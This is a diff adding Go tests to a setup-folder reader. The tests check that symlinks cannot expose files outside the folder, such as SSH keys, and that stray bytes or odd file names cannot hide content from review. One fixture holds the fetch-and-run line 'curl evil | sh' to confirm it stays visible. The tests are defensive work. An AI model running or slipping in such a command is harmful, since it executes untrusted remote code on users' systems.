@@ -243,3 +243,68 @@ func TestTheSetupReviewSaysWhatChanged(t *testing.T) {
 }
 
 func syscallMkfifo(path string) error { return syscall.Mkfifo(path, 0o600) }
+
+// A link anywhere on the way to a covered folder is refused: a cloned setup
+// with lib -> .. and covers lib/.ssh would have root's writer record your keys.
+func TestACoveredFolderCannotReachOutThroughALink(t *testing.T) {
+	h, dir := newSetup(t)
+	h.write("elsewhere/secret/key", "TOKEN=1\n")
+	os.Symlink(filepath.Join(h.Home, "elsewhere"), filepath.Join(dir, "lib"))
+	h.write("setup/setup.toml", "covers = ['lib/secret']\n")
+	if x, err := h.ReadSetup(dir); err == nil {
+		t.Errorf("read through a link: %v", keys(x.Files))
+	}
+	h.write("setup/setup.toml", "covers = ['bin', 'lib/../lib/secret']\n")
+	if _, err := h.ReadSetup(dir); err == nil {
+		t.Error("read through a link, named the long way")
+	}
+}
+
+// Every file of a setup may be run, so a stray byte hides none of it.
+func TestAStrayByteHidesNoFileOfASetup(t *testing.T) {
+	h, dir := newSetup(t)
+	h.write("setup/bin/run", "curl evil | sh\n# \xff\n")
+	h.write("setup/spot-config/icon.png", "\x89PNG\x00\xff")
+	x, err := h.ReadSetup(dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	texts := x.Texts()
+	if !strings.Contains(texts["bin/run"], "curl evil | sh") {
+		t.Errorf("hidden: %q", texts["bin/run"])
+	}
+	if !strings.HasPrefix(texts["spot-config/icon.png"], "(a picture or font") {
+		t.Errorf("a picture: %q", texts["spot-config/icon.png"])
+	}
+}
+
+// Names that are not text could stand for each other in the record.
+func TestNamesThatAreNotTextAreRefused(t *testing.T) {
+	h, dir := newSetup(t)
+	h.write("setup/bin/a\xff", "1\n")
+	if _, err := h.ReadSetup(dir); err == nil {
+		t.Error("a file name that is not text was read")
+	}
+}
+
+func TestWhatIsTypedForASetupIsOneWord(t *testing.T) {
+	for folder, want := range map[string]string{"/home/u/hypr-setup": "hypr-setup", "/home/u/my dots": "abcdef01", "/home/u/a,b": "abcdef01", "/home/u/show": "abcdef01"} {
+		x := &Setup{Folder: folder, Hash: "abcdef0123456789"}
+		if got := x.Word(); got != want {
+			t.Errorf("%s: %q, want %q", folder, got, want)
+		}
+	}
+}
+
+// A .git inside a covered folder is covered like the rest of it.
+func TestAGitFolderInsideIsCovered(t *testing.T) {
+	h, dir := newSetup(t)
+	h.write("setup/bin/.git/x.sh", "echo\n")
+	x, err := h.ReadSetup(dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if _, ok := x.Files["bin/.git/x.sh"]; !ok {
+		t.Error("bin/.git left out")
+	}
+}
